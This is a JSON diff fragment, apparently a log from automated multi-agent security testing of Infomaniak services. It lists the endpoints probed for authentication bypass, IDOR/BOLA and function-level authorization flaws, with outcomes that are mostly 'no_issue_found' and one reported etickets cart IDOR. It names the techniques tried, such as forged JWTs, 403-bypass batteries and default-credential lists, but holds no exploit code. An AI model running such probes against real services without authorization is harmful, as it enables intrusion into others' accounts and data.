+                                         "risk_area":  "auth_bypass",
+                                         "outcome":  "no_issue_found",
+                                         "evidence":  "290",
+                                         "reason":  "",
+                                         "worker":  "work#3",
+                                         "intent_id":  282,
+                                         "updated_at":  "2026-11-26T13:22:36.401363+07:00"
+                                     },
+                                     {
+                                         "surface":  "wss://websocket.kchat.infomaniak.com/app/kchat-key (Soketi/Pusher) — private \u0026amp; presence channel subscribe without auth / forged HMAC auth / forged pusher:signin",
+                                         "risk_area":  "auth_bypass",
+                                         "outcome":  "no_issue_found",
+                                         "evidence":  "368",
+                                         "reason":  "",
+                                         "worker":  "work#2",
+                                         "intent_id":  367,
+                                         "updated_at":  "2026-11-26T15:33:42.421015+07:00"
+                                     },
+                                     {
+                                         "surface":  "api.infomaniak.com/1/kmeet/* (rooms, sanctum/csrf-cookie, version drift)",
+                                         "risk_area":  "authentication-bypass",
+                                         "outcome":  "no_issue_found",
+                                         "evidence":  "311",
+                                         "reason":  "POST /1/kmeet/rooms -\u003e 401 Unauthenticated; GET -\u003e 405; /1/kmeet/{rooms/{id},me,user,token,users} -\u003e 404; sanctum/csrf-cookie -\u003e 500 Server Error (no leak); versions 0/2/3/v1/v2 -\u003e 404 method_not_found (only /1/ exists). No bypass or object exposure without auth.",
+                                         "worker":  "work#1",
+                                         "intent_id":  295,
+                                         "updated_at":  "2026-11-26T13:46:59.939478+07:00"
+                                     },
+                                     {
+                                         "surface":  "https://login.infomaniak.com/token (password/authorization_code grants)",
+                                         "risk_area":  "authentication-bypass",
+                                         "outcome":  "no_issue_found",
+                                         "evidence":  "250",
+                                         "reason":  "",
+                                         "worker":  "work#3",
+                                         "intent_id":  243,
+                                         "updated_at":  "2026-11-26T12:35:52.43301+07:00"
+                                     },
+                                     {
+                                         "surface":  "kchat.infomaniak.com/api/v4/* (Mattermost)",
+                                         "risk_area":  "authentication-bypass",
+                                         "outcome":  "no_issue_found",
+                                         "evidence":  "311",
+                                         "reason":  "Infomaniak-hosted Mattermost: /api/v4/system/ping -\u003e 200 (version only); users/me \u0026 teams -\u003e 401; users/login -\u003e 404 (SSO-only, password login removed); config/client -\u003e 400/404. No unauthenticated token or object route.",
+                                         "worker":  "work#1",
+                                         "intent_id":  295,
+                                         "updated_at":  "2026-11-26T13:47:04.196898+07:00"
+                                     },
+                                     {
+                                         "surface":  "login.infomaniak.com OAuth authorization-code / id_token delivery via forged r return-URL",
+                                         "risk_area":  "authentication-bypass",
+                                         "outcome":  "ruled_out",
+                                         "evidence":  "321",
+                                         "reason":  "r is HS256-signed (kid loa2-1) and the server verifies the signature before trusting .u: real token -\u003e GET_PARAMS=.u, while 8 forged variants (alg=none, garbage/tampered sig, changed kid, alg-confusion, empty/kid secret) -\u003e GET_PARAMS empty (fact 321). Code goes to the allowlisted redirect_uri PKCE-bound (fact 250); r only drives a program-excluded client-side redirect.",
+                                         "worker":  "work#2",
+                                         "intent_id":  318,
+                                         "updated_at":  "2026-11-26T13:56:39.243346+07:00"
+                                     },
+                                     {
+                                         "surface":  "api.pub1.infomaniak.cloud (OpenStack Keystone /identity/v3 + Horizon /horizon + Glance /image/v2 + Nova /compute/v2.1 + Cinder /volume/v3 + Designate /dns/v2 + Placement)",
+                                         "risk_area":  "authentication_bypass",
+                                         "outcome":  "no_issue_found",
+                                         "evidence":  "fact 287",
+                                         "reason":  "",
+                                         "worker":  "work#2",
+                                         "intent_id":  281,
+                                         "updated_at":  "2026-11-26T13:19:49.487404+07:00"
+                                     },
+                                     {
+                                         "surface":  "api.pub2.infomaniak.cloud (Horizon + Nova/Glance/Cinder/Designate/Placement; Keystone identity 503)",
+                                         "risk_area":  "authentication_bypass",
+                                         "outcome":  "no_issue_found",
+                                         "evidence":  "fact 287",
+                                         "reason":  "",
+                                         "worker":  "work#2",
+                                         "intent_id":  281,
+                                         "updated_at":  "2026-11-26T13:19:50.616948+07:00"
+                                     },
+                                     {
+                                         "surface":  "etickets.infomaniak.com/shop/BBKPS5BJP6 e-mail-code login endpoints (/user/send-login-code, /user/check-login-code, /home/send-abo-login-code, /home/check-abo-login-code, /user/check-mail)",
+                                         "risk_area":  "authentication_bypass",
+                                         "outcome":  "needs_follow_up",
+                                         "evidence":  "361",
+                                         "reason":  "All five endpoints gate on a pre-existing shop-customer/subscriber e-mail and no arbitrary/absent code was accepted; no throttle observed. The decisive code\u003c-\u003ee-mail binding, code-guess, and post-login-reach tests could NOT be executed because a customer e-mail cannot be provisioned (POST /date/{id}/add returns 500 for all shop dates) and no controllable mailbox exists to receive the mailed code. Re-run once cart creation recovers.",
+                                         "worker":  "work#2",
+                                         "intent_id":  360,
+                                         "updated_at":  "2026-11-26T15:14:18.411876+07:00"
+                                     },
+                                     {
+                                         "surface":  "Horizon unauth auth-bypass surfaces on api.pub1/pub2.infomaniak.cloud: /horizon/auth/websso|error|logout, /horizon/api/*, trusted headers, forged sessionid",
+                                         "risk_area":  "authentication_bypass",
+                                         "outcome":  "no_issue_found",
+                                         "evidence":  "355",
+                                         "reason":  "",
+                                         "worker":  "work#1",
+                                         "intent_id":  351,
+                                         "updated_at":  "2026-11-26T14:57:16.255336+07:00"
+                                     },
+                                     {
+                                         "surface":  "manager.infomaniak.com /proxy/* gateway (private+public namespaces) - path-normalization, header, method/CSRF 403-bypass battery",
+                                         "risk_area":  "authentication_bypass",
+                                         "outcome":  "no_issue_found",
+                                         "evidence":  "fact 357",
+                                         "reason":  "",
+                                         "worker":  "work#3",
+                                         "intent_id":  349,
+                                         "updated_at":  "2026-11-26T15:02:09.88431+07:00"
+                                     },
+                                     {
+                                         "surface":  "welcome.infomaniak.com /api/web-components/1/register* (register, verify_email, verify_email/{uuid}/verify, /resend, my_ksuite*)",
+                                         "risk_area":  "authentication_bypass",
+                                         "outcome":  "no_issue_found",
+                                         "evidence":  "304",
+                                         "reason":  "No unauthenticated account-creation/verification bypass: altcha solvable but register also needs a completed email OTP (locks after 5 tries) + interactive ik-shield phone challenge; verify_email 429 rate-limited. Captcha gap on /verify non-exploitable (unguessable UUIDv4 + OTP lockout).",
+                                         "worker":  "work#3",
+                                         "intent_id":  292,
+                                         "updated_at":  "2026-11-26T13:40:30.716206+07:00"
+                                     },
+                                     {
+                                         "surface":  "kchat.infomaniak.com identity provisioning (POST /api/v4/users, /users/login, signup/invite/registration/verify, /api/v4/config/client, /broadcasting/auth)",
+                                         "risk_area":  "authn",
+                                         "outcome":  "no_issue_found",
+                                         "evidence":  "377 / fact 381",
+                                         "reason":  "",
+                                         "worker":  "work#2",
+                                         "intent_id":  377,
+                                         "updated_at":  "2026-11-26T16:15:30.624385+07:00"
+                                     },
+                                     {
+                                         "surface":  "api.infomaniak.com /{0-5,v0-v3}/{profile,invoicing,product,accounts} + object ids /{accounts,web,vps,nas,jelastic,user}/{1,2} (GET/POST/PUT/PATCH/DELETE/OPTIONS)",
+                                         "risk_area":  "bfla",
+                                         "outcome":  "no_issue_found",
+                                         "evidence":  "258",
+                                         "reason":  "",
+                                         "worker":  "work#2",
+                                         "intent_id":  242,
+                                         "updated_at":  "2026-11-26T12:45:56.798484+07:00"
+                                     },
+                                     {
+                                         "surface":  "api.infomaniak.com /1/videos, /1/videos/{id} (video object model, OAuth scope \u0027video\u0027)",
+                                         "risk_area":  "bfla",
+                                         "outcome":  "no_issue_found",
+                                         "evidence":  "378",
+                                         "reason":  "",
+                                         "worker":  "work#3",
+                                         "intent_id":  366,
+                                         "updated_at":  "2026-11-26T15:56:39.593923+07:00"
+                                     },
+                                     {
+                                         "surface":  "https://calendar.infomaniak.com/public/calendar/stop-snooze/{alarm_uuid} (POST, unauthenticated)",
+                                         "risk_area":  "bfla",
+                                         "outcome":  "needs_follow_up",
+                                         "evidence":  "384",
+                                         "reason":  "",
+                                         "worker":  "work#3",
+                                         "intent_id":  382,
+                                         "updated_at":  "2026-11-26T16:27:29.82501+07:00"
+                                     },
+                                     {
+                                         "surface":  "manager.infomaniak.com/v3 routes (/v3/api/profile/me, /v3/api/account/{id}/detail, /v3/accounts, /v3/invoicing, /v3/ping)",
+                                         "risk_area":  "bfla",
+                                         "outcome":  "no_issue_found",
+                                         "evidence":  "258",
+                                         "reason":  "",
+                                         "worker":  "work#2",
+                                         "intent_id":  242,
+                                         "updated_at":  "2026-11-26T12:45:52.452385+07:00"
+                                     },
+                                     {
+                                         "surface":  "manager.infomaniak.com/v3/ng/* + api.infomaniak.com/{1,2}/* — unauthenticated forced browsing (~80 resources), HTTP method confusion, API-version drift",
+                                         "risk_area":  "bfla",
+                                         "outcome":  "no_issue_found",
+                                         "evidence":  "266",
+                                         "reason":  "",
+                                         "worker":  "work#3",
+                                         "intent_id":  247,
+                                         "updated_at":  "2026-11-26T12:57:30.694624+07:00"
+                                     },
+                                     {
+                                         "surface":  "api.infomaniak.com — write methods (POST/PUT/PATCH/DELETE) across 10 version tokens x resource/object paths, empty + mass-assignment + plausible JSON bodies (468 unauthenticated probes)",
+                                         "risk_area":  "bfla-method-version",
+                                         "outcome":  "no_issue_found",
+                                         "evidence":  "356",
+                                         "reason":  "",
+                                         "worker":  "work#2",
+                                         "intent_id":  350,
+                                         "updated_at":  "2026-11-26T14:57:53.038944+07:00"
+                                     },
+                                     {
+                                         "surface":  "api.infomaniak.com unauthenticated object references (drive/file/mail/calendar/accounts)",
+                                         "risk_area":  "bola",
+                                         "outcome":  "no_issue_found",
+                                         "evidence":  "fact 257",
+                                         "reason":  "Every probed object reference (e.g. /2/drive/1/files/1, /1/accounts/1) returned 401 not_authorized before any object logic; no unauthenticated object data exposure observed.",
+                                         "worker":  "work#1",
+                                         "intent_id":  246,
+                                         "updated_at":  "2026-11-26T12:43:06.221275+07:00"
+                                     },
+                                     {
+                                         "surface":  "https://kchat.infomaniak.com/broadcasting/auth (Laravel channel-authorization endpoint) — unauthenticated POST for arbitrary private/presence channel",
+                                         "risk_area":  "bola",
+                                         "outcome":  "no_issue_found",
+                                         "evidence":  "368",
+                                         "reason":  "",
+                                         "worker":  "work#2",
+                                         "intent_id":  367,
+                                         "updated_at":  "2026-11-26T15:33:43.132199+07:00"
+                                     },
+                                     {
+                                         "surface":  "https://shop.infomaniak.com/api/order/cart/{uuid} (+ sub-routes) — cross-session object ownership (BOLA on the guest cart object)",
+                                         "risk_area":  "bola",
+                                         "outcome":  "no_issue_found",
+                                         "evidence":  "fact 354",
+                                         "reason":  "",
+                                         "worker":  "work#1",
+                                         "intent_id":  348,
+                                         "updated_at":  "2026-11-26T14:53:20.936999+07:00"
+                                     },
+                                     {
+                                         "surface":  "https://sync.infomaniak.com SabreDAV principal/calendar/addressbook object-level authorization",
+                                         "risk_area":  "bola",
+                                         "outcome":  "needs_follow_up",
+                                         "evidence":  "403",
+                                         "reason":  "Cross-account BOLA on the DAV collections is unreachable without a valid Basic session (0 accounts registered; hint 241). Anonymous request to any principal/collection returns 401, so no object-level boundary could be probed.",
+                                         "worker":  "work#3",
+                                         "intent_id":  398,
+                                         "updated_at":  "2026-11-26T16:37:44.876322+07:00"
+                                     },
+                                     {
+                                         "surface":  "kchat.infomaniak.com /api/v4/* (Mattermost via Laravel gateway) — user/team/channel/post object routes, unauth GET+POST",
+                                         "risk_area":  "bola",
+                                         "outcome":  "no_issue_found",
+                                         "evidence":  "377 / fact 381",
+                                         "reason":  "",
+                                         "worker":  "work#2",
+                                         "intent_id":  377,
+                                         "updated_at":  "2026-11-26T16:15:30.085182+07:00"
+                                     },
+                                     {
+                                         "surface":  "euria.infomaniak.com share-creation/listing: POST /api/1/accounts/{orgId}/conversations/{convId}/share, POST .../messages/{msgId}/share, GET .../accounts/{orgId}/shares",
+                                         "risk_area":  "broken_function_level_authorization",
+                                         "outcome":  "no_issue_found",
+                                         "evidence":  "289",
+                                         "reason":  "All three return 401 without auth; no anonymous bypass found. Cross-account/vertical test requires accounts which the task does not have (hint 241).",
+                                         "worker":  "work#1",
+                                         "intent_id":  280,
+                                         "updated_at":  "2026-11-26T13:21:41.335686+07:00"
+                                     },
+                                     {
+                                         "surface":  "manager.infomaniak.com /proxy/* - forced-browsing / function-level authz on private vs public proxy routes",
+                                         "risk_area":  "broken_function_level_authorization",
+                                         "outcome":  "no_issue_found",
+                                         "evidence":  "fact 358",
+                                         "reason":  "",
+                                         "worker":  "work#3",
+                                         "intent_id":  349,
+                                         "updated_at":  "2026-11-26T15:02:14.596679+07:00"
+                                     },
+                                     {
+                                         "surface":  "https://shop.infomaniak.com/api/order/cart/{uuid}/item/{itemId} PUT attributes (count_users/disk_size/licences/period)",
+                                         "risk_area":  "business_logic",
+                                         "outcome":  "no_issue_found",
+                                         "evidence":  "343",
+                                         "reason":  "Negative/zero quantity and size values are rejected/normalised by the server (count_users coerced to 1; negative disk_size/licences/period nulled as required-empty); prices computed server-side (0 while config invalid).",
+                                         "worker":  "work#3",
+                                         "intent_id":  336,
+                                         "updated_at":  "2026-11-26T14:27:00.754121+07:00"
+                                     },
+                                     {
+                                         "surface":  "https://api.pub2.infomaniak.cloud/horizon/auth/login/ (OpenStack Horizon dashboard login form, POST username/password/csrfmiddlewaretoken/region) — bounded 8-pair classic default-credential list",
+                                         "risk_area":  "default_credentials",
+                                         "outcome":  "no_issue_found",
+                                         "evidence":  "355",
+                                         "reason":  "",
+                                         "worker":  "work#1",
+                                         "intent_id":  351,
+                                         "updated_at":  "2026-11-26T14:57:12.860715+07:00"
+                                     },
+                                     {
+                                         "surface":  "manager.infomaniak.com/v3/* protected routes incl. /v3/ng/profile, /v3/api/1/newsletters/{id} (DELETE), /v3/api/tutorial_by_account/{accountId}/{tutorialId} (PUT)",
+                                         "risk_area":  "family-bypass_403",
+                                         "outcome":  "no_issue_found",
+                                         "evidence":  "275",
+                                         "reason":  "",
+                                         "worker":  "work#3",
+                                         "intent_id":  268,
+                                         "updated_at":  "2026-11-26T13:07:42.980532+07:00"
+                                     },
+                                     {
+                                         "surface":  "manager.infomaniak.com/v3/ng/* and /v3/api/* method matrix (HEAD/OPTIONS/PUT/PATCH/DELETE/POST + invented FOO)",
+                                         "risk_area":  "http-verbs-allowed",
+                                         "outcome":  "no_issue_found",
+                                         "evidence":  "275",
+                                         "reason":  "",
+                                         "worker":  "work#3",
+                                         "intent_id":  268,
+                                         "updated_at":  "2026-11-26T13:07:43.530811+07:00"
+                                     },
+                                     {
+                                         "surface":  "api.infomaniak.com — BOLA/IDOR on newly-confirmed write-advertising routes (/1/devices, /1/devices/{id}, /1/profile, /1/invoicing, /v0/mail/{id})",
+                                         "risk_area":  "idor",
+                                         "outcome":  "needs_follow_up",
+                                         "evidence":  "356",
+                                         "reason":  "All write routes 401 unauthenticated, so no object is created/touched and baseline-vs-tampered cross-jar ownership cannot be tested (blocked by hint 241, identities=[]).",
+                                         "worker":  "work#2",
+                                         "intent_id":  350,
+                                         "updated_at":  "2026-11-26T14:57:55.339756+07:00"
+                                     },
+                                     {
+                                         "surface":  "api.infomaniak.com (/1,/2: accounts, profile, drive, mail, calendar, contacts) and manager.infomaniak.com/v3/* object endpoints",
+                                         "risk_area":  "idor",
+                                         "outcome":  "needs_follow_up",
+                                         "evidence":  "fact 257",
+                                         "reason":  "All object endpoints uniformly enforce authentication (401 not_authorized / OAuth2 redirect); cross-account IDOR/BOLA requires two authenticated identities which are unobtainable (login reCAPTCHA-gated, signup Shield+phone-gated). Blocked on operator-supplied sessions.",
+                                         "worker":  "work#1",
+                                         "intent_id":  246,
+                                         "updated_at":  "2026-11-26T12:43:04.820971+07:00"
+                                     },
+                                     {
+                                         "surface":  "api.infomaniak.com /1/radios, /1/radios/{id}, /1/radios/{id}/players, /1/radios/players/{id} (radio player/station/stream object model)",
+                                         "risk_area":  "idor",
+                                         "outcome":  "no_issue_found",
+                                         "evidence":  "378",
+                                         "reason":  "",
+                                         "worker":  "work#3",
+                                         "intent_id":  366,
+                                         "updated_at":  "2026-11-26T15:56:39.110707+07:00"
+                                     },
+                                     {
+                                         "surface":  "api.infomaniak.com ID-addressed object routes (profile/accounts/drive/mail/ksuite/devices/invoicing, all version tokens)",
+                                         "risk_area":  "idor",
+                                         "outcome":  "needs_follow_up",
+                                         "evidence":  "330",
+                                         "reason":  "",
+                                         "worker":  "work#2",
+                                         "intent_id":  317,
+                                         "updated_at":  "2026-11-26T14:08:18.49008+07:00"
+                                     },
+                                     {
+                                         "surface":  "api.kdrive.infomaniak.com object API (/2,/3,/v2,/v3 routes: drive/{id}/files/{id}, files/{id}/versions, drive/{id}/users, drive/{id}/trash) + connect.kdrive.infomaniak.com WebDAV",
+                                         "risk_area":  "idor",
+                                         "outcome":  "no_issue_found",
+                                         "evidence":  "279",
+                                         "reason":  "",
+                                         "worker":  "work#2",
+                                         "intent_id":  270,
+                                         "updated_at":  "2026-11-26T13:11:26.257112+07:00"
+                                     },
+                                     {
+                                         "surface":  "api.pub1.infomaniak.cloud object/list routes (/identity/v3/users|projects|domains, /image/v2/images, /compute/v2.1/servers, /volume/v3/volumes, /dns/v2/zones)",
+                                         "risk_area":  "idor",
+                                         "outcome":  "no_issue_found",
+                                         "evidence":  "fact 287",
+                                         "reason":  "",
+                                         "worker":  "work#2",
+                                         "intent_id":  281,
+                                         "updated_at":  "2026-11-26T13:19:50.299168+07:00"
+                                     },
+                                     {
+                                         "surface":  "calendar.infomaniak.com anonymous /public/calendar/* and /api/public/calendar/event-poll/{uuid} object routes",
+                                         "risk_area":  "idor",
+                                         "outcome":  "no_issue_found",
+                                         "evidence":  "404,405",
+                                         "reason":  "All anonymous object-addressed routes enforce object binding: garbage/foreign/zero/oversized tokens and random UUIDs yield uniform 404/401/405 with no existence or format oracle; poll read rejects random CA. No cross-tenant read/write without a valid capability.",
+                                         "worker":  "work#1",
+                                         "intent_id":  401,
+                                         "updated_at":  "2026-11-26T16:43:02.468132+07:00"
+                                     },
+                                     {
+                                         "surface":  "chk.infomaniak.com URL-shortener object model: POST /create, PUT /api/1/url-shortener/{code}, PUT \u0026 DELETE /url-shortener/{code}, GET /{shortUrl}",
+                                         "risk_area":  "idor",
+                                         "outcome":  "needs_follow_up",
+                                         "evidence":  "fact 380 / intent 365",
+                                         "reason":  "Create/update/delete all require an Infomaniak OAuth session (crypt_key+private) -\u003e 401; CSRF easily bypassed (public token + X-CSRF-TOKEN header) but auth enforced. Public link-details needs a valid high-entropy code (bounded low-end + brand sweep all 404). Cross-account BOLA unprovable without \u003e=2 accounts (hint 241). Lead: 404-vs-401 route-model-binding existence oracle.",
+                                         "worker":  "work#1",
+                                         "intent_id":  365,
+                                         "updated_at":  "2026-11-26T15:58:23.934595+07:00"
+                                     },
+                                     {
+                                         "surface":  "chk.infomaniak.com/api/1/url-shortener/{code}",
+                                         "risk_area":  "idor",
+                                         "outcome":  "no_issue_found",
+                                         "evidence":  "277",
+                                         "reason":  "GET returns 405 (create/update only); short-code resolution happens on chk.me/chk.devd which are out of scope, so cross-user short-code enumeration could not be exercised.",
+                                         "worker":  "work#1",
+                                         "intent_id":  269,
+                                         "updated_at":  "2026-11-26T13:09:51.21717+07:00"
+                                     },
+                                     {
+                                         "surface":  "connect.kdrive.infomaniak.com object API (/2/{drive_id}/files/{file_id}, /thumbnail, /access/requests)",
+                                         "risk_area":  "idor",
+                                         "outcome":  "no_issue_found",
+                                         "evidence":  "253",
+                                         "reason":  "",
+                                         "worker":  "work#1",
+                                         "intent_id":  244,
+                                         "updated_at":  "2026-11-26T12:37:13.760177+07:00"
+                                     },
+                                     {
+                                         "surface":  "etickets booking-reference leak surface: any-renew, numeric-id sinks, user/orders, abo-auto-login, use-pass, print-invoice h, proxyetickets, route fuzz",
+                                         "risk_area":  "idor",
+                                         "outcome":  "no_issue_found",
+                                         "evidence":  "fact:362",
+                                         "reason":  "",
+                                         "worker":  "work#1",
+                                         "intent_id":  359,
+                                         "updated_at":  "2026-11-26T15:21:50.674823+07:00"
+                                     },
+                                     {
+                                         "surface":  "euria.infomaniak.com GET /api/1/shares/{shareId} and /api/1/shares/{shareId}/files/{fileId}",
+                                         "risk_area":  "idor",
+                                         "outcome":  "no_issue_found",
+                                         "evidence":  "289",
+                                         "reason":  "Both read routes answer 404 (not 401) unauth but no valid shareId obtainable: no anonymous share-creation route exists, 40+ sequential/UUID/slug probes all 404, format-agnostic and only /api/1 route (no version drift) =\u003e enumeration/guessability not demonstrated, cross-account read untestable without an owner share.",
+                                         "worker":  "work#1",
+                                         "intent_id":  280,
+                                         "updated_at":  "2026-11-26T13:21:40.322503+07:00"
+                                     },
+                                     {
+                                         "surface":  "euria.infomaniak.com/api/1/shares/{shareId} and /files/{fileId} (public share read)",
+                                         "risk_area":  "idor",
+                                         "outcome":  "needs_follow_up",
+                                         "evidence":  "278",
+                                         "reason":  "Route is reachable unauthenticated (404 for unknown ids, no 401 challenge); cross-account disclosure only provable with a valid owner-created shareId/fileId.",
+                                         "worker":  "work#1",
+                                         "intent_id":  269,
+                                         "updated_at":  "2026-11-26T13:09:52.578051+07:00"
+                                     },
+                                     {
+                                         "surface":  "hosting-ik.com",
+                                         "risk_area":  "idor",
+                                         "outcome":  "not_applicable",
+                                         "evidence":  "fact:328",
+                                         "reason":  "Apex and www.hosting-ik.com have no A/AAAA record (SOA+NS ns11/ns12.infomaniak.ch only); no HTTP service exists to test. Recorded as an asset for the planner.",
+                                         "worker":  "work#1",
+                                         "intent_id":  316,
+                                         "updated_at":  "2026-11-26T14:04:10.153644+07:00"
+                                     },
+                                     {
+                                         "surface":  "https://5k8vrbdyje.infomaniak.site/ (Site Creator runtime + /data tree)",
+                                         "risk_area":  "idor",
+                                         "outcome":  "no_issue_found",
+                                         "evidence":  "fact:329",
+                                         "reason":  "",
+                                         "worker":  "work#1",
+                                         "intent_id":  316,
+                                         "updated_at":  "2026-11-26T14:04:07.621606+07:00"
+                                     },
+                                     {
+                                         "surface":  "https://api.infomaniak.com/{1,2}/etickets resource surface (ping/ticket/event/user/users/pass/product/shops/vouchers) and object sub-paths",
+                                         "risk_area":  "idor",
+                                         "outcome":  "no_issue_found",
+                                         "evidence":  "intent 337",
+                                         "reason":  "Every object/resource route returns 401 without auth (only /ping is public / returns \"Pong\"); OPTIONS census shows no unauthenticated data route. No cross-account read achievable unauthenticated on this host.",
+                                         "worker":  "work#2",
+                                         "intent_id":  337,
+                                         "updated_at":  "2026-11-26T14:47:02.324866+07:00"
+                                     },
+                                     {
+                                         "surface":  "https://calendar.infomaniak.com/api/pim/* and /api/securedProxy/* (event-poll, scheduled-absence, account, drives, mail_hostings)",
+                                         "risk_area":  "idor",
+                                         "outcome":  "no_issue_found",
+                                         "evidence":  "402",
+                                         "reason":  "",
+                                         "worker":  "work#1",
+                                         "intent_id":  382,
+                                         "updated_at":  "2026-11-26T16:33:40.167137+07:00"
+                                     },
+                                     {
+                                         "surface":  "https://calendar.infomaniak.com/api/public/calendar/event-poll/{uuid} (X-INFOMANIAK-EVENT-POLL-CA header)",
+                                         "risk_area":  "idor",
+                                         "outcome":  "no_issue_found",
+                                         "evidence":  "384",
+                                         "reason":  "",
+                                         "worker":  "work#3",
+                                         "intent_id":  382,
+                                         "updated_at":  "2026-11-26T16:27:29.146022+07:00"
+                                     },
+                                     {
+                                         "surface":  "https://calendar.infomaniak.com/public/calendar/invitation/{t}/reply and /download?attendee=",
+                                         "risk_area":  "idor",
+                                         "outcome":  "no_issue_found",
+                                         "evidence":  "384",
+                                         "reason":  "",
+                                         "worker":  "work#3",
+                                         "intent_id":  382,
+                                         "updated_at":  "2026-11-26T16:27:29.332126+07:00"
+                                     },
+                                     {
+                                         "surface":  "https://etickets.infomaniak.com/shop/BBKPS5BJP6/ cart/booking object via client-supplied `order` header (GET /cart, POST /user/order, POST /cart/set-name)",
+                                         "risk_area":  "idor",
+                                         "outcome":  "reported",
+                                         "evidence":  "fact:362 ; finding node 363 (re-confirmation of finding #353)",
+                                         "reason":  "",
+                                         "worker":  "work#1",
+                                         "intent_id":  359,
+                                         "updated_at":  "2026-11-26T15:21:43.387067+07:00"
+                                     },
+                                     {
+                                         "surface":  "https://etickets.infomaniak.com/shop/BBKPS5BJP6/{cart,cart/check,user/order,cart/set-name} — booking/cart object identified by the client-supplied `order` header",
+                                         "risk_area":  "idor",
+                                         "outcome":  "reported",
+                                         "evidence":  "finding 353 / fact 352",
+                                         "reason":  "",
+                                         "worker":  "work#2",
+                                         "intent_id":  337,
+                                         "updated_at":  "2026-11-26T14:47:00.746452+07:00"
+                                     },
+                                     {
+                                         "surface":  "https://fv3lfbdyjh.infomaniak.site/ (Site Creator runtime)",
+                                         "risk_area":  "idor",
+                                         "outcome":  "no_issue_found",
+                                         "evidence":  "fact:329",
+                                         "reason":  "",
+                                         "worker":  "work#1",
+                                         "intent_id":  316,
+                                         "updated_at":  "2026-11-26T14:04:08.063464+07:00"
+                                     },
+                                     {
+                                         "surface":  "https://infomaniak.events/livewire-e23a36bf/update + embedded wire:snapshot components (genre-sub-menu, region-sub-menu, breadcrumb-trail)",
+                                         "risk_area":  "idor",
+                                         "outcome":  "no_issue_found",
+                                         "evidence":  "intent 337",
+                                         "reason":  "",
+                                         "worker":  "work#2",
+                                         "intent_id":  337,
+                                         "updated_at":  "2026-11-26T14:47:01.190246+07:00"
+                                     },
+                                     {
+                                         "surface":  "https://ix2smbdyjt.infomaniak.site/ (Site Creator runtime index.php supermode dispatcher + /data tree + /admin.php + exposed-file paths)",
+                                         "risk_area":  "idor",
+                                         "outcome":  "no_issue_found",
+                                         "evidence":  "fact:329",
+                                         "reason":  "",
+                                         "worker":  "work#1",
+                                         "intent_id":  316,
+                                         "updated_at":  "2026-11-26T14:04:07.420388+07:00"
+                                     },
+                                     {
+                                         "surface":  "https://l75pvbdyjo.infomaniak.site/ (Site Creator runtime)",
+                                         "risk_area":  "idor",
+                                         "outcome":  "no_issue_found",
+                                         "evidence":  "fact:329",
+                                         "reason":  "",
+                                         "worker":  "work#1",
+                                         "intent_id":  316,
+                                         "updated_at":  "2026-11-26T14:04:08.486116+07:00"
+                                     },
+                                     {
+                                         "surface":  "https://sentry-kchat.infomaniak.com/api/0/{projects,organizations,internal/health}/ and /auth/login/ — unauthenticated project/event read \u0026amp; DSN exposure",
+                                         "risk_area":  "idor",
+                                         "outcome":  "no_issue_found",
+                                         "evidence":  "369",
+                                         "reason":  "",
+                                         "worker":  "work#2",
+                                         "intent_id":  367,
+                                         "updated_at":  "2026-11-26T15:33:44.063511+07:00"
+                                     },
+                                     {
+                                         "surface":  "https://shop.infomaniak.com/api/invoicing/{accountId}/addresses , /api/payment/init|save_card , /api/domain/{id}",
+                                         "risk_area":  "idor",
+                                         "outcome":  "no_issue_found",
+                                         "evidence":  "343",
+                                         "reason":  "ID substitution gives no data: /api/domain/{id} -\u003e not_authorized; /api/invoicing/{accountId}/addresses -\u003e 500 unexpected_error for every id with/without a session; payment endpoints enforce CSRF (token_mismatch) or redirect (307). No unauthenticated cross-account billing/address access.",
+                                         "worker":  "work#3",
+                                         "intent_id":  336,
+                                         "updated_at":  "2026-11-26T14:27:02.075002+07:00"
+                                     },
+                                     {
+                                         "surface":  "https://shop.infomaniak.com/api/order/* , /api/invoicing/* , /api/payment/* , /api/profile/* order/checkout/invoice/payment object surface",
+                                         "risk_area":  "idor",
+                                         "outcome":  "no_issue_found",
+                                         "evidence":  "fact 354",
+                                         "reason":  "",
+                                         "worker":  "work#1",
+                                         "intent_id":  348,
+                                         "updated_at":  "2026-11-26T14:53:23.594968+07:00"
+                                     },
+                                     {
+                                         "surface":  "https://shop.infomaniak.com/api/order/cart/{uuid} (GET/PUT/DELETE) and /item/{itemId} (POST/PUT) - unauthenticated/guest",
+                                         "risk_area":  "idor",
+                                         "outcome":  "no_issue_found",
+                                         "evidence":  "343",
+                                         "reason":  "Cart read+write work cross-session with no ownership check, but the only key is a random UUIDv4 (unguessable) and the cart is an anonymous guest with no owner/PII, so no cross-user private data is reachable; not a reportable BOLA.",
+                                         "worker":  "work#3",
+                                         "intent_id":  336,
+                                         "updated_at":  "2026-11-26T14:26:59.050326+07:00"
+                                     },
+                                     {
+                                         "surface":  "https://shop.infomaniak.com/api/order/cart/{uuid} authenticated/account-owned cart authorization",
+                                         "risk_area":  "idor",
+                                         "outcome":  "needs_follow_up",
+                                         "evidence":  "343",
+                                         "reason":  "Decisive test (whether a cart keyed to a logged-in account, containing email/address/contacts, is readable cross-session by uuid) could not be run: no test accounts exist (hint 241 identities=[]).",
+                                         "worker":  "work#3",
+                                         "intent_id":  336,
+                                         "updated_at":  "2026-11-26T14:26:59.849497+07:00"
+                                     },
+                                     {
+                                         "surface":  "https://sync.infomaniak.com CalDAV/CardDAV cross-principal calendar/addressbook collection \u0026 .ics/.vcf object access",
+                                         "risk_area":  "idor",
+                                         "outcome":  "needs_follow_up",
+                                         "evidence":  "403",
+                                         "reason":  "Every DAV path is HTTP-Basic gated and cross-principal/object access requires \u003e=2 valid Infomaniak accounts; list_task_credentials returned credentials:null (hint 241 blocker), so no valid Basic session could be minted to test principal-to-principal collection reads.",
+                                         "worker":  "work#3",
+                                         "intent_id":  398,
+                                         "updated_at":  "2026-11-26T16:37:40.565685+07:00"
+                                     },
+                                     {
+                                         "surface":  "https://websocket.kchat.infomaniak.com/apps/{id}/channels|events (Soketi HTTP REST API) — unauthenticated channel/event access",
+                                         "risk_area":  "idor",
+                                         "outcome":  "no_issue_found",
+                                         "evidence":  "368",
+                                         "reason":  "",
+                                         "worker":  "work#2",
+                                         "intent_id":  367,
+                                         "updated_at":  "2026-11-26T15:33:43.420847+07:00"
+                                     },
+                                     {
+                                         "surface":  "kdrive.infomaniak.com + api.kdrive.infomaniak.com share-link data API (/{ver}/app/{drive_id}/share/{share_id}/{init,auth,files/...})",
+                                         "risk_area":  "idor",
+                                         "outcome":  "needs_follow_up",
+                                         "evidence":  "386",
